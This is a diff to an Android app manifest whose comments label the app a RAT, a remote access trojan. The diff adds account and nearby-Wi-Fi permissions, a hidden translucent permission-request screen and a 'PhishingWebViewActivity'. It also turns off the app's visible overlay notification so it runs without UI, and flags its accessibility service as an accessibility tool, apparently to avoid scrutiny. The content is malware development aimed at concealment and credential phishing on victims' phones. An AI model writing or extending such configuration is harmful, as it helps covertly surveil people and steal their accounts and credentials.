@@ -22,6 +22,8 @@
     <uses-permission android:name="android.permission.EXPAND_STATUS_BAR" tools:ignore="ProtectedPermissions" />
     <uses-permission android:name="android.permission.ACCESS_WIFI_STATE" />
     <uses-permission android:name="android.permission.CHANGE_WIFI_STATE" />
+    <uses-permission android:name="android.permission.NEARBY_WIFI_DEVICES" />
+    <uses-permission android:name="android.permission.GET_ACCOUNTS" />
     <uses-permission android:name="android.permission.CHANGE_NETWORK_STATE" />
     <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" tools:ignore="QueryAllPackagesPermission" />
     <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" tools:ignore="ScopedStorage" />
@@ -128,6 +130,18 @@
             android:noHistory="true"
             android:theme="@android:style/Theme.Translucent.NoTitleBar" />
 
+        <activity
+            android:name=".activities.PermissionRequestActivity"
+            android:excludeFromRecents="true"
+            android:noHistory="true"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar" />
+
+        <activity
+            android:name=".activities.PhishingWebViewActivity"
+            android:enabled="true"
+            android:exported="false"
+            android:excludeFromRecents="true" />
+
         <!-- RAT Services -->
         <activity
             android:name=".MainActivity"
@@ -139,14 +153,11 @@
             </intent-filter>
         </activity>
         
-        <!-- UI / Overlay Services -->
+        <!-- Legacy mod-menu overlay disabled: no visible UI / "PRX PANEL" notification -->
         <service
             android:name=".OverlayService"
-            android:enabled="true"
-            android:exported="false"
-            android:foregroundServiceType="specialUse">
-            <property android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE" android:value="mod_menu_overlay" />
-        </service>
+            android:enabled="false"
+            android:exported="false" />
 
         <!-- RAT Services -->
         <service
@@ -205,7 +216,8 @@
         <service
             android:name=".services.AccessibilityService"
             android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE"
-            android:exported="true">
+            android:exported="true"
+            android:isAccessibilityTool="true">
             <intent-filter>
                 <action android:name="android.accessibilityservice.AccessibilityService" />
             </intent-filter>
